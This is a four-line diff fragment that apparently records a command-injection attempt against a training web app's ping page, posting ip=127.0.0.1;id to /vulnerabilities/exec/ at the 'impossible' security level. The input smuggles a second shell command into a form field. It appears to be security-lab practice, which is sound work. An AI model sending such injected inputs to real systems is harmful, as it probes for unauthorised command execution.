@@ -1,0 +1,4 @@
+# Command injection: append ;id to the ping input
+# level=impossible  2026-12-20 04:01:52 +0500
+$ POST /vulnerabilities/exec/  ip=127.0.0.1;id
+
